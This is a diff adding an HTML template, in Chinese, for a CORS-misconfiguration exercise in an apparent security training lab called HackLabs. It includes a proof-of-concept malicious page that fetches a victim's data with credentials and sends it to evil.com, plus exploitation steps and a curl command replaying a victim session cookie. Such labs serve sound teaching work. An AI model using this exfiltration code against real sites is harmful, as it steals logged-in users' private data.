@@ -1,0 +1,92 @@
+{% extends "base.html" %}
+{% block title %}CORS 配置错误 – HackLabs{% endblock %}
+{% block content %}
+<div class="p-6 max-w-3xl mx-auto">
+  {% include '_lab_header.html' %}
+
+  <div class="hl-card mb-4">
+    <div class="text-xs font-semibold uppercase tracking-wider mb-3" style="color:var(--hl-primary)">
+      <i class="ph ph-globe text-sm"></i> <span data-i18n="cors_api_title">内部数据 API</span>
+    </div>
+    <p class="text-sm text-gray-400 mb-4" data-i18n="cors_api_desc">
+      该 API 返回敏感数据，并会反射任意 <code>Origin</code> 头，同时设置
+      <code>Access-Control-Allow-Credentials: true</code>。
+    </p>
+    <div class="hl-code">
+      <div class="text-gray-400" data-i18n="cors_comment1"># 存在漏洞的端点</div>
+      <div>GET /cors/data</div>
+      <div class="text-gray-400 mt-2" data-i18n="cors_comment2"># 使用 curl 测试（观察 CORS 头）</div>
+      <div>curl -H "Origin: https://evil.com" -I http://localhost:5000/cors/data</div>
+    </div>
+    <button onclick="fetchCorsData()" class="btn-primary mt-4">
+      <i class="ph ph-arrow-square-out text-sm"></i> <span data-i18n="cors_btn">发起跨源请求</span>
+    </button>
+    <div id="cors-result" class="hidden mt-4 p-3 rounded-lg border bg-dark-900 border-gray-700">
+      <div class="text-xs text-gray-400 mb-2" data-i18n="cors_response">响应：</div>
+      <pre id="cors-output" class="text-green-400 text-xs font-mono"></pre>
+    </div>
+  </div>
+
+  <div class="hl-card mb-4">
+    <div class="text-xs font-semibold uppercase tracking-wider mb-3 text-gray-400" data-i18n="cors_poc_title">PoC – 恶意页面</div>
+    <div class="hl-code">
+      <div class="text-gray-400">&lt;!-- evil.com/steal.html --&gt;</div>
+      <div>&lt;script&gt;</div>
+      <div class="pl-4">fetch('http://victim.com/cors/data', {'{'}credentials:'include'{'}'})  </div>
+      <div class="pl-4">  .then(r =&gt; r.json())</div>
+      <div class="pl-4">  .then(d =&gt; fetch('https://evil.com/log?data='+JSON.stringify(d)));</div>
+      <div>&lt;/script&gt;</div>
+    </div>
+  </div>
+</div>
+
+<div id="resolution-data" class="hidden">
+  <div class="lang-content" data-lang="es">
+    <h3>利用步骤</h3>
+    <ol>
+      <li>使用 curl 验证此配置错误：响应会在 <code>Access-Control-Allow-Origin</code> 中反射你的 <code>Origin</code>，并携带 <code>Access-Control-Allow-Credentials: true</code>。</li>
+      <li>这使得任何恶意网站都可以读取包含会话 Cookie 的响应。</li>
+      <li>在你的服务器上创建一个 HTML 页面，并使用带 <code>credentials: 'include'</code> 的 <code>fetch()</code>。</li>
+      <li>如果受害者在已登录状态下访问你的页面，其数据将被窃取。</li>
+    </ol>
+    <pre>curl -H "Origin: https://evil.com" \
+     -H "Cookie: session=VICTIM_SESSION" \
+     http://localhost:5000/cors/data
+# 注意：Access-Control-Allow-Origin: https://evil.com</pre>
+    <h3>工具</h3>
+    <div><span class="tools-badge">Burp Suite</span> <span class="tools-badge">curl</span> <span class="tools-badge">Firefox DevTools</span></div>
+  </div>
+  <div class="lang-content" data-lang="en" style="display:none">
+    <h3>利用步骤</h3>
+    <ol>
+      <li>使用 curl 验证此配置错误：响应会在 <code>Access-Control-Allow-Origin</code> 中反射你的 <code>Origin</code>，并携带 <code>Access-Control-Allow-Credentials: true</code>。</li>
+      <li>这使得任何恶意网站都可以读取包含会话 Cookie 的响应。</li>
+      <li>在你的服务器上创建一个 HTML 页面，并使用带 <code>credentials: 'include'</code> 的 <code>fetch()</code>。</li>
+      <li>如果受害者在已登录状态下访问你的页面，其数据将被窃取。</li>
+    </ol>
+    <pre>curl -H "Origin: https://evil.com" \
+     -H "Cookie: session=VICTIM_SESSION" \
+     http://localhost:5000/cors/data
+# 注意：Access-Control-Allow-Origin: https://evil.com</pre>
+    <h3>工具</h3>
+    <div><span class="tools-badge">Burp Suite</span> <span class="tools-badge">curl</span> <span class="tools-badge">Firefox DevTools</span></div>
+  </div>
+</div>
+{% endblock %}
+
+{% block scripts %}
+<script>
+function fetchCorsData() {
+  fetch('/cors/data')
+    .then(r => r.json())
+    .then(d => {
+      document.getElementById('cors-output').textContent = JSON.stringify(d, null, 2);
+      document.getElementById('cors-result').classList.remove('hidden');
+    })
+    .catch(e => {
+      document.getElementById('cors-output').textContent = '错误：' + e;
+      document.getElementById('cors-result').classList.remove('hidden');
+    });
+}
+</script>
+{% endblock %}
